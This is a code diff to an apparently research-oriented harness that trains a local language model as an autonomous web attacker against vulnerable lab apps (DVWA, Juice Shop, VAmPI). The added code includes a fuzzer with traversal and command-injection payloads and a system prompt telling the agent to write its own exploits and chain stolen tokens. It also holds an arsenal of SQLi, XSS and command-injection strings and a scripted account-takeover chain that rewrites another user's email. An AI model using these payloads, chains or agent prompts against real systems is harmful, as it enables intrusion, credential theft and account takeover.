@@ -21,12 +21,14 @@ import requests
 VLLM_URL = "http://127.0.0.1:8000/v1/chat/completions"
 MODEL_NAME = "havoc0x"
 UA = "Mozilla/5.0 (SecurityResearch; authorized-lab-test)"
-MAX_STEPS = 12
+MAX_STEPS = 14
 TIMEOUT = 15
 
 # Target KAYA-BUG (dibobot banyak biar flag-true naik). DVWA = bug beragam & reliable
-# (sqli/xss/cmd-inj), juice-shop = auth-bypass + mass-assignment. Endpoint mati dibuang.
+# (sqli/xss/cmd-inj), juice-shop = auth-bypass + mass-assignment, VAmPI = chaining (JWT->IDOR/BOLA)
+# + info-leak. Endpoint mati dibuang.
 DVWA = "http://localhost:8080"
+VAMPI = "http://localhost:5000"
 TARGETS = [
     # --- DVWA (butuh cookie session low; harness auto-login) ---
     DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit",      # SQLi (error-sig + union)
@@ -37,19 +39,28 @@ TARGETS = [
     # --- Juice Shop (auth-bypass + mass-assignment reliable) ---
     "http://localhost:3000/rest/user/login",                 # SQLi auth-bypass (test_login)
     "http://localhost:3000/api/Users",                        # mass-assignment register (role=admin)
+    # --- VAmPI (CHAINING + info-leak + DISCOVERY) ---
+    VAMPI + "/",                                               # DISCOVERY: root only, model map sendiri
+    VAMPI + "/users/v1/login",                                # chain start: login -> JWT
+    VAMPI + "/users/v1/_debug",                               # info-leak: semua password plaintext
+    VAMPI + "/users/v1/name1",                                # BOLA target (chain via http+token)
     # --- sedikit endpoint "aman" biar model latihan juga conclude not_confirmed jujur ---
     "http://localhost:3000/api/Products/1",
     "http://localhost:3000/api/Feedbacks",
 ]
 # bobot: target kaya-bug diulang biar proporsi episode "ada peluang flag" tinggi
 TARGET_WEIGHTS = {
-    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit": 3,
-    DVWA + "/vulnerabilities/sqli_blind/?id=1&Submit=Submit": 2,
-    DVWA + "/vulnerabilities/xss_r/?name=hello": 3,
+    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit": 2,
+    DVWA + "/vulnerabilities/sqli_blind/?id=1&Submit=Submit": 1,
+    DVWA + "/vulnerabilities/xss_r/?name=hello": 2,
     DVWA + "/vulnerabilities/xss_s/": 1,
-    DVWA + "/vulnerabilities/exec/": 3,
-    "http://localhost:3000/rest/user/login": 3,
-    "http://localhost:3000/api/Users": 3,
+    DVWA + "/vulnerabilities/exec/": 2,
+    "http://localhost:3000/rest/user/login": 2,
+    "http://localhost:3000/api/Users": 2,
+    VAMPI + "/": 2,                 # discovery
+    VAMPI + "/users/v1/login": 3,   # chaining (penting)
+    VAMPI + "/users/v1/_debug": 2,  # info-leak
+    VAMPI + "/users/v1/name1": 3,   # BOLA chain
     "http://localhost:3000/api/Products/1": 1,
     "http://localhost:3000/api/Feedbacks": 1,
 }
@@ -59,6 +70,17 @@ for _t in TARGETS:
 
 SESSION = requests.Session()
 SESSION.headers.update({"User-Agent": UA})
+
+_VAMPI_READY = [False]
+def _vampi_init():
+    """VAmPI butuh /createdb sekali buat populate user. Idempotent."""
+    if _VAMPI_READY[0]:
+        return
+    try:
+        SESSION.get(VAMPI + "/createdb", timeout=TIMEOUT)
+        _VAMPI_READY[0] = True
+    except Exception:
+        pass
 
 _DVWA_READY = [False]
 def _dvwa_login():
@@ -96,6 +118,8 @@ def _get(url, **kw):
     kw.setdefault("allow_redirects", kw.pop("follow", True))
     if isinstance(url, str) and (":8080" in url or "/vulnerabilities/" in url):
         _dvwa_login()
+    if isinstance(url, str) and ":5000" in url:
+        _vampi_init()
     return SESSION.get(url, **kw)
 
 def tool_get_headers(args):
@@ -360,6 +384,115 @@ def tool_test_cmd_inject(args):
     except Exception as e:
         return "ERROR: %s" % e
 
+def tool_http(args):
+    """HTTP request generik buat CHAINING: GET/POST/PUT/DELETE dgn headers custom
+    (termasuk Authorization: Bearer <token dari step sebelumnya>) + json/data body.
+    Deteksi by-evidence:
+    - broken_object_auth_confirmed: modif/hapus resource punya ORANG LAIN berhasil (2xx) pakai token user biasa
+      (args sertakan 'victim' = identitas korban yang beda dari pelaku -> bukti akses lintas-objek).
+    - info_leak_confirmed: response bocorin rahasia (password/secret/token/private key/hash) milik banyak user.
+    args: url, method(GET/POST/PUT/DELETE), headers(dict), json(dict) atau data, victim(opsional str), actor(opsional str)."""
+    url = fix_url(args.get("url"))
+    if not url:
+        return "ERROR: need url"
+    if ":5000" in url: _vampi_init()
+    if ":8080" in url or "/vulnerabilities/" in url: _dvwa_login()
+    method = (args.get("method") or "GET").upper()
+    headers = args.get("headers") or {}
+    if isinstance(headers, str):
+        try: headers = json.loads(headers)
+        except Exception: headers = {}
+    jbody = args.get("json"); dbody = args.get("data")
+    victim = args.get("victim"); actor = args.get("actor")
+    try:
+        fn = {"GET": SESSION.get, "POST": SESSION.post, "PUT": SESSION.put,
+              "DELETE": SESSION.delete, "PATCH": SESSION.patch}.get(method, SESSION.get)
+        kw = {"timeout": TIMEOUT, "allow_redirects": False, "headers": headers}
+        if jbody is not None: kw["json"] = jbody
+        elif dbody is not None: kw["data"] = dbody
+        r = fn(url, **kw)
+        body = r.text[:1500]
+        # info leak: >=2 kredensial/secret berbeda bocor
+        leak_hits = len(re.findall(r'"(?:password|passwd|secret|api[_-]?key|private[_-]?key|token|hash)"\s*:\s*"[^"]+"', body, re.I))
+        plain_pw = len(re.findall(r'"password"\s*:\s*"[^"]+"', body, re.I))
+        info_leak = bool(leak_hits >= 2 or plain_pw >= 2)
+        # broken object auth: aksi tulis/hapus (PUT/DELETE/PATCH/POST) ke resource korban != pelaku, status 2xx
+        is_write = method in ("PUT", "DELETE", "PATCH", "POST")
+        cross_obj = bool(victim and actor and str(victim) != str(actor) and str(victim) in url)
+        broken_obj = bool(is_write and cross_obj and 200 <= r.status_code < 300)
+        return json.dumps({"url": url[:160], "method": method, "status": r.status_code,
+                           "used_authorization": bool(headers.get("Authorization") or headers.get("authorization")),
+                           "info_leak_confirmed": info_leak, "leaked_secret_count": leak_hits + plain_pw,
+                           "broken_object_auth_confirmed": broken_obj,
+                           "victim": victim, "actor": actor,
+                           "resp_snippet": body[:260]})
+    except Exception as e:
+        return "ERROR: %s" % e
+
+def tool_fuzz(args):
+    """FUZZING anomali generatif: kirim beberapa payload ke param, bandingin response
+    (status/body_len/timing) vs BASELINE (nilai normal). Flag anomaly_confirmed kalau ada
+    payload yg bikin deviasi BESAR & reproducible (bukan sekali fluke) -> indikasi vektor baru.
+    args: url, param, payloads(list) ATAU auto(bool untuk set bawaan), baseline(str nilai normal)."""
+    url = fix_url(args.get("url")); param = args.get("param")
+    if not url or not param:
+        return "ERROR: need url and param"
+    payloads = args.get("payloads")
+    if not payloads:
+        payloads = ["'", '"', "<x>", "${7*7}", "{{7*7}}", "../../etc/passwd",
+                    "0", "-1", "99999999", "null", "true", "[]", "%00", "`id`"]
+    if isinstance(payloads, str):
+        payloads = [payloads]
+    baseline_val = args.get("baseline", "1")
+    sep = "&" if "?" in url else "?"
+    def req(val):
+        import time as _t
+        if re.search(r"[?&]%s=" % re.escape(param), url):
+            u = re.sub(r"([?&]%s=)[^&]*" % re.escape(param), r"\g<1>" + requests.utils.quote(str(val)), url)
+        else:
+            u = url + sep + param + "=" + requests.utils.quote(str(val))
+        t0 = _t.time()
+        try:
+            r = _get(u, follow=False); return r.status_code, len(r.text), round(_t.time() - t0, 2), r.text
+        except Exception:
+            return 0, 0, 0, ""
+    try:
+        bs, bl, bt, _ = req(baseline_val)
+        results = []; anomalies = []
+        for p in payloads[:14]:
+            st, ln, el, bodytxt = req(p)
+            dev_status = (st != bs and st != 0)
+            dev_len = (bl > 0 and abs(ln - bl) / max(bl, 1) > 0.5)
+            dev_time = (el >= 4.0 and bt < 2.0)
+            has_err = bool(re.search(r"SQL syntax|Traceback|Exception|stack trace|error in your SQL|49|343", bodytxt, re.I)) and ("${7*7}" == p or "{{7*7}}" == p or "'" in p)
+            anom = dev_status or dev_len or dev_time or has_err
+            results.append({"payload": p[:30], "status": st, "len": ln, "elapsed": el,
+                            "dev_status": dev_status, "dev_len": dev_len, "dev_time": dev_time, "err_or_eval": has_err})
+            if anom:
+                # reproducibility: ulang sekali, harus tetap anomali
+                st2, ln2, el2, _ = req(p)
+                repro = (st2 == st) or (bl > 0 and abs(ln2 - bl) / max(bl, 1) > 0.5) or (el2 >= 4.0)
+                if repro:
+                    anomalies.append({"payload": p[:30], "why": {"status": dev_status, "len": dev_len, "time": dev_time, "eval_or_err": has_err}})
+        return json.dumps({"url": url[:140], "param": param, "baseline": {"status": bs, "len": bl, "time": bt},
+                           "tested": len(results), "anomaly_confirmed": bool(anomalies),
+                           "anomalies": anomalies[:5], "all_results": results[:14]})
+    except Exception as e:
+        return "ERROR: %s" % e
+
+def _custom_exploit_evidence(stdout):
+    """Verifikasi HARNESS (bukan model) apakah stdout exploit buatan model berisi BUKTI NYATA.
+    Anti-FP: model print 'vulnerable'/'success' doang TIDAK dihitung. Harus ada artefak konkret:
+    OS output (uid=/gid=), JWT token, password/hash bocor, /etc/passwd, atau data lintas-user."""
+    s = stdout or ""
+    checks = {
+        "os_cmd_output": bool(re.search(r"uid=\d+\([^)]*\)\s+gid=\d+|root:.*:0:0:", s)),
+        "jwt_token": bool(re.search(r"eyJ[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{5,}", s)),
+        "leaked_creds": len(re.findall(r'"(?:password|passwd|secret|hash|api[_-]?key)"\s*:\s*"[^"]+"', s, re.I)) >= 2,
+        "passwd_file": bool(re.search(r"root:x:0:0:|/bin/bash\b.*\n.*:/", s)),
+    }
+    return any(checks.values()), {k: v for k, v in checks.items() if v}
+
 def tool_run_code(args):
     import subprocess as _sp
     code = args.get("code", "")
@@ -370,7 +503,15 @@ def tool_run_code(args):
         out = p.stdout.strip() or p.stderr.strip()
         try:
             res = json.loads(out); s = res.get("stdout", ""); e = res.get("error")
-            return ("STDOUT:\n%s" % s[:1000]) + (("\nERROR: %s" % e) if e else "")
+            confirmed, why = _custom_exploit_evidence(s)
+            tail = ""
+            if confirmed:
+                # tandai flag resmi supaya verdict-gate & nudge mengenalinya sebagai bukti nyata
+                tail = "\n" + json.dumps({"custom_exploit_confirmed": True, "evidence_kinds": list(why.keys())})
+            else:
+                tail = "\n" + json.dumps({"custom_exploit_confirmed": False,
+                    "note": "stdout has no concrete artefact (OS output/JWT/leaked creds). Printing 'vulnerable' is NOT proof — make your exploit print the actual secret/command-output."})
+            return ("STDOUT:\n%s" % s[:1000]) + (("\nERROR: %s" % e) if e else "") + tail
         except Exception:
             return out[:1100]
     except _sp.TimeoutExpired:
@@ -383,6 +524,7 @@ TOOLS = {"get_headers": tool_get_headers, "get_body_summary": tool_get_body_summ
          "test_login": tool_test_login, "test_cookie_jwt": tool_test_cookie_jwt,
          "test_idor": tool_test_idor, "test_mass_assignment": tool_test_mass_assignment,
          "test_cmd_inject": tool_test_cmd_inject,
+         "http": tool_http, "fuzz": tool_fuzz,
          "run_code": tool_run_code}
 
 SYSTEM = (
@@ -403,7 +545,12 @@ SYSTEM = (
     '- test_idor {"url":"<obj url ending in an id>","id_values":[1,2,3]}  -> fetch several object ids without auth; returns idor_confirmed=true if multiple distinct objects are readable (broken access / read other users data).\n'
     '- test_mass_assignment {"url":"<register/update endpoint>","evil_field":"role","evil_value":"admin"}  -> send a forbidden field; returns mass_assignment_confirmed=true if the server accepts it (privilege escalation / balance tamper).\n'
     '- test_cmd_inject {"url":"<exec/ping endpoint>","param":"ip","payload":"127.0.0.1;id"}  -> inject an OS command; returns cmd_injection_confirmed=true if command output (uid=.. gid=..) appears (RCE, FATAL).\n'
-    '- run_code {"code":"<python>"}  -> WRITE YOUR OWN tool. Runs your Python in a sandbox (requests available; lab hosts only, no file write, no shell, ~18s). print() findings.\n\n'
+    '- http {"url":"...","method":"PUT","headers":{"Authorization":"Bearer <token>"},"json":{...},"actor":"me","victim":"name1"}  -> raw HTTP request for CHAINING. Carry a token you obtained earlier. Returns info_leak_confirmed=true (response leaks 2+ passwords/secrets) and broken_object_auth_confirmed=true (a write/delete to ANOTHER user resource — victim != actor, present in the url — succeeds 2xx).\n'
+    '- fuzz {"url":"...","param":"id","baseline":"1"}  -> FUZZ a param with many payloads vs a baseline; returns anomaly_confirmed=true if some payload causes a large, REPRODUCIBLE deviation (status/length/timing/template-eval) — a lead to a NEW attack vector.\n'
+    '- run_code {"code":"<python>"}  -> WRITE YOUR OWN EXPLOIT. Runs your Python in a sandbox (requests available; lab hosts only, ~18s). Returns custom_exploit_confirmed=true ONLY if your stdout prints a concrete artefact (OS output uid=, a JWT, 2+ leaked creds, /etc/passwd). Printing "vulnerable" is NOT proof — your code must print the actual secret/output.\n\n'
+    "DISCOVERY: when you are given only a root URL and no parameter, use get_body_summary and probe_path to MAP endpoints and parameters yourself, then attack what you find. Do not wait to be told the param.\n"
+    "CHAINING (new attack via combining bugs): bugs compound. Example chain: register+login -> grab the auth token -> call http with that Authorization header to read/modify ANOTHER user's object (set actor=you, victim=the other user). Use the OUTPUT of one step (token, id, secret) as the INPUT of the next. A chain that modifies another user's data = broken_object_auth_confirmed.\n"
+    "INVENTING TECHNIQUES: if no built-in tool fits (JWT re-sign, race condition, multi-step business logic, SSTI ${7*7}->49), WRITE the exploit yourself with run_code and make it PRINT the proof.\n\n"
     "PAYLOAD ARSENAL (these are proven building blocks — PICK and ADAPT to the target param/context, do not fire blindly; always read the test_param flags afterwards):\n"
     "- SQLi: '  |  ' OR '1'='1  |  ' OR 1=1--  |  ' OR SLEEP(5)--  |  ')) OR SLEEP(5)-- -  |  1' UNION SELECT user,password FROM users--  |  1' AND '1'='1\n"
     "- XSS: '  |  \"><script>alert(1)</script>  |  <img src=x onerror=alert(1)>  |  \"><svg onload=alert(1)>  |  javascript:alert(1)\n"
@@ -415,7 +562,7 @@ SYSTEM = (
     "HARD RULES:\n"
     "- NEVER claim a result from a tool you did not call. Only state what the tool output actually shows.\n"
     '- The "verdict" field MUST be EXACTLY one of two strings: "vulnerable" or "not_confirmed". NEVER put a flag name (like "xss_unescaped_confirmed" or "open_redirect_confirmed") as the verdict, and NEVER combine with "|". Flag names go in "vuln_class", not "verdict".\n'
-    '- verdict="vulnerable" is ALLOWED ONLY IF a tool output literally contains one of these with value true: xss_unescaped_confirmed, sql_error_signature, sql_time_blind_confirmed, sqli_dump_confirmed, open_redirect_confirmed, auth_bypass_confirmed, jwt_weak_confirmed, idor_confirmed, mass_assignment_confirmed, cmd_injection_confirmed. A plain HTTP 200/500, a status code, a reflection, or "STDOUT: ..." is NOT proof. No such true flag -> verdict MUST be "not_confirmed".\n'
+    '- verdict="vulnerable" is ALLOWED ONLY IF a tool output literally contains one of these with value true: xss_unescaped_confirmed, sql_error_signature, sql_time_blind_confirmed, sqli_dump_confirmed, open_redirect_confirmed, auth_bypass_confirmed, jwt_weak_confirmed, idor_confirmed, mass_assignment_confirmed, cmd_injection_confirmed, broken_object_auth_confirmed, info_leak_confirmed, anomaly_confirmed, custom_exploit_confirmed, chain_confirmed. A plain HTTP 200/500, a status code, a reflection, or "STDOUT: ..." is NOT proof. No such true flag -> verdict MUST be "not_confirmed".\n'
     '- READ YOUR OWN TOOL OUTPUT: if a *_confirmed/sql_error_signature flag shows true, you MUST conclude verdict="vulnerable" and quote that exact line in "evidence". Do NOT say not_confirmed when a flag already proved it.\n'
     "- A confirmed flag is PERMANENT: once ANY earlier tool output in this session showed a true flag, the target IS vulnerable. Do NOT downgrade to not_confirmed just because a LATER probe returned false. Conclude vulnerable and cite the earlier true-flag line.\n"
     '- The "evidence" field must be the EXACT tool line that contains the true flag (copy it). If you cannot copy such a line, you do not have a bug -> not_confirmed.\n'
@@ -445,7 +592,8 @@ def vllm_chat(messages, max_tokens=420, temperature=0.7):
 _HARD_FLAGS = ("xss_unescaped_confirmed", "sql_error_signature", "sql_time_blind_confirmed",
                "open_redirect_confirmed", "auth_bypass_confirmed", "jwt_weak_confirmed",
                "idor_confirmed", "mass_assignment_confirmed", "cmd_injection_confirmed",
-               "sqli_dump_confirmed")
+               "sqli_dump_confirmed", "broken_object_auth_confirmed", "info_leak_confirmed",
+               "anomaly_confirmed", "custom_exploit_confirmed")
 
 def _history_has_flag(history):
     for h in history:
@@ -461,7 +609,7 @@ def _tried_sharp_vector(history):
     Agresif: dorong coba vektor tajam dulu sebelum nyerah, TAPI verdict-gate tetap jaga FP 0%."""
     for h in history:
         t = h.get("tool")
-        if t in _SHARP_TOOLS:
+        if t in _SHARP_TOOLS or t in ("http", "fuzz"):
             return True
         if t == "test_param":
             pl = str((h.get("args") or {}).get("payload", ""))
@@ -469,6 +617,38 @@ def _tried_sharp_vector(history):
             if re.search(r"\bor\b|union|sleep|select|<script|onerror|onload|;\s*id|\|\s*id|/etc/passwd|//", pl, re.I):
                 return True
     return False
+
+def _flags_in(result_str):
+    return [f for f in _HARD_FLAGS if ('"%s": true' % f) in result_str or ('"%s":true' % f) in result_str]
+
+def _detect_chain(history):
+    """CHAIN by-evidence: model pakai ARTEFAK (token/id/secret) dari output step sebelumnya
+    sebagai INPUT step berikutnya yang menghasilkan flag true. Bukti 'serangan bertahap baru'.
+    Return (is_chain, evidence_str) — deteksi HARNESS, bukan klaim model (anti-FP)."""
+    # kumpulkan token-token (JWT / auth_token) yang MUNCUL di output tool sebelumnya
+    seen_tokens = []
+    for idx, h in enumerate(history):
+        res = str(h.get("result", ""))
+        # token yang keluar dari step ini (hasil login/leak)
+        for m in re.findall(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,})", res):
+            seen_tokens.append((idx, m))
+        for m in re.findall(r'"auth_token"\s*:\s*"([^"]{16,})"', res):
+            seen_tokens.append((idx, m))
+    if not seen_tokens:
+        return False, None
+    # cari step BERIKUTNYA yang: (a) pakai token itu di args, (b) hasilnya flag true
+    for idx, h in enumerate(history):
+        args_s = json.dumps(h.get("args", {}) or {})
+        res = str(h.get("result", ""))
+        flags_here = _flags_in(res)
+        if not flags_here:
+            continue
+        for tidx, tok in seen_tokens:
+            if tidx < idx and (tok[:24] in args_s):  # token dari step sebelumnya dipakai di sini
+                return True, ("chain: token from step %d reused in step %d -> %s (flag %s)"
+                              % (tidx + 1, idx + 1, h.get("tool"), ",".join(flags_here)))
+    return False, None
+
 
 def _suggest_vector(target, history):
     """Saran vektor tajam yang RELEVAN dengan target & belum dicoba (buat nudge persistence)."""
@@ -484,11 +664,24 @@ def _suggest_vector(target, history):
         return 'There is an injectable parameter here. Use test_param with a REAL SQLi exploit payload like "\' OR \'1\'=\'1" or "1\' UNION SELECT user,password FROM users--" (not just a bare quote) and read sqli_dump_confirmed / sql_error_signature.'
     if ("xss" in low or "name=" in low):
         return 'There is a reflected parameter here. Use test_param with an HTML-breaking XSS payload like "<script>alert(1)</script>" or "<img src=x onerror=alert(1)>" and read xss_unescaped_confirmed.'
-    return 'You have not tried a real exploit payload yet. Pick a class-specific payload from the arsenal (not just a bare quote) and run a test_* tool before concluding.'
+    if "_debug" in low or "feedback" in low or "products" in low:
+        return 'No obvious injection? FUZZ it: fuzz {"url":"%s","param":"id","baseline":"1"} to find an anomaly, or http GET to check for a secret/data leak (info_leak_confirmed).' % target
+    if ":5000" in low:
+        return 'This is an API. Chain it: register+login via http to get a token, then reuse the token to hit another user\'s object. Or fuzz a param for anomalies, or write a custom exploit with run_code that PRINTS the leaked secret.'
+    return 'You have not tried a real exploit payload yet. Pick a class-specific payload from the arsenal (not just a bare quote), or FUZZ the param, or write a custom exploit with run_code that prints the actual secret. Run a real test before concluding.'
 
 def _start_hint(target):
-    """Arahkan langsung ke vektor yang tepat biar model nggak buang step probe_path dulu."""
+    """Arahkan langsung ke vektor yang tepat biar model nggak buang step probe_path dulu.
+    Untuk root VAmPI (discovery): JANGAN kasih param, dorong eksplorasi sendiri."""
     low = (target or "").lower()
+    if low.rstrip("/").endswith(":5000") or low.rstrip("/") == VAMPI.lower():
+        return " This is an API ROOT with NO hint. DISCOVER endpoints yourself: get_body_summary then probe_path (/users/v1, /books/v1, /createdb). Map the API, then attack what you find."
+    if "/users/v1/login" in low:
+        return " Chain start: POST here (http) with a registered user to get an auth_token, THEN reuse that token in an http call to another user's resource (actor=you, victim=name1) to prove broken object auth. Or inspect the token with test_cookie_jwt."
+    if "_debug" in low:
+        return " This debug endpoint may leak secrets. GET it with http and read info_leak_confirmed (2+ passwords/secrets exposed)."
+    if "/users/v1/name" in low:
+        return " BOLA target. First register+login (http) to get a token, then use http with that Authorization to PUT/DELETE this OTHER user's resource (actor=you, victim=name1). broken_object_auth_confirmed if a write succeeds 2xx."
     if "login" in low:
         return " This is a LOGIN endpoint — go straight for an auth-bypass with test_login (email=\"' OR 1=1--\"). Do NOT probe paths."
     if "/exec" in low:
@@ -504,7 +697,7 @@ def _start_hint(target):
 def run_episode(target, ep_id):
     messages = [{"role": "system", "content": SYSTEM},
                 {"role": "user", "content": "Authorized lab target URL: %s\nBegin. One JSON object.%s" % (target, _start_hint(target))}]
-    history = []; attempts = []; seen_calls = {}; forced = False; pushed = [False]
+    history = []; attempts = []; seen_calls = {}; forced = False; pushed = [False]; chain_nudged = [False]
 
     def force_conclude(tag):
         messages.append({"role": "user", "content": "Stop. Based ONLY on the tool outputs above, respond now with EXACTLY {\"done\":true,\"verdict\":\"vulnerable|not_confirmed\",\"vuln_class\":...,\"evidence\":<exact tool output string you actually saw>,\"analysis\":...}. Do not invent results. If no tool output proves a bug, verdict is 'not_confirmed'."})
@@ -584,14 +777,29 @@ def run_episode(target, ep_id):
                       "You may CONCLUDE verdict=\"vulnerable\" now and quote this exact line as evidence. "
                       "A confirmed flag stays valid even if later tests return false." % _ff)
         if repeated: nudge += "\n\n[GUARD] That exact call was REFUSED (duplicate). Change approach completely or conclude."
+        # NUDGE CHAIN: model nyerang resource user VAmPI (PUT/DELETE/GET name1/2) tanpa token -> tuntun alur chain
+        _has_token = bool(re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.|auth_token)",
+                                    " ".join(str(h.get("result", "")) for h in history)))
+        if (":5000" in str(targs.get("url", "")) and re.search(r"/users/v1/(name|admin)", str(targs.get("url", "")))
+                and tname in ("http", "test_idor") and not _has_token and not chain_nudged[0]):
+            chain_nudged[0] = True
+            nudge += ("\n\n[CHAIN] To attack another user's object you need a token FIRST. Do this chain: "
+                      "1) http POST /users/v1/register {\"username\":\"atk\",\"password\":\"Passw0rd!1\",\"email\":\"atk@t.local\"} "
+                      "2) http POST /users/v1/login {\"username\":\"atk\",\"password\":\"Passw0rd!1\"} -> copy the auth_token "
+                      "3) http PUT /users/v1/name1/email with headers {\"Authorization\":\"Bearer <that token>\"}, json {\"email\":\"pwn@evil.local\"}, actor=\"atk\", victim=\"name1\" -> broken_object_auth_confirmed.")
         if stuck >= 3: nudge += "\n\n[GUARD] You are stuck repeating vectors. CONCLUDE NOW based on evidence so far."
-        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, run_code."
+        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, http, fuzz, run_code."
         if step >= MAX_STEPS - 1: nudge += "\n\n[GUARD] Almost out of steps. CONCLUDE NOW."
         elif len(attempts) >= 3: nudge += "\n\n[attempts:\n" + "\n".join("- " + a for a in attempts[-5:]) + "\nSwitch vuln class, try run_code, or conclude.]"
         messages.append({"role": "user", "content": "TOOL RESULT:\n%s%s\n\nNext JSON object." % (result[:1500], nudge)})
     else:
         forced = True; force_conclude("exhaust")
-    return {"episode": ep_id, "target": target, "steps": len(history), "forced_conclusion": forced, "transcript": history}
+    is_chain, chain_ev = _detect_chain(history)
+    distinct_flags = sorted(set(f for h in history for f in _flags_in(str(h.get("result", "")))))
+    return {"episode": ep_id, "target": target, "steps": len(history), "forced_conclusion": forced,
+            "chain_confirmed": is_chain, "chain_evidence": chain_ev,
+            "distinct_flags": distinct_flags, "multi_bug": len(distinct_flags) >= 2,
+            "transcript": history}
 
 def main():
     ap = argparse.ArgumentParser()
@@ -611,9 +819,10 @@ def main():
     print("[selfplay-vllm] vLLM ready. episodes=%d concurrency=%d" % (args.episodes, args.concurrency), flush=True)
     try:
         _dvwa_login()
-        print("[selfplay-vllm] DVWA session ready=%s" % _DVWA_READY[0], flush=True)
+        _vampi_init()
+        print("[selfplay-vllm] DVWA ready=%s VAmPI ready=%s" % (_DVWA_READY[0], _VAMPI_READY[0]), flush=True)
     except Exception as e:
-        print("[selfplay-vllm] DVWA setup warn: %s" % e, flush=True)
+        print("[selfplay-vllm] lab setup warn: %s" % e, flush=True)
 
     lock = threading.Lock()
     n_done = [0]; n_vuln = [0]
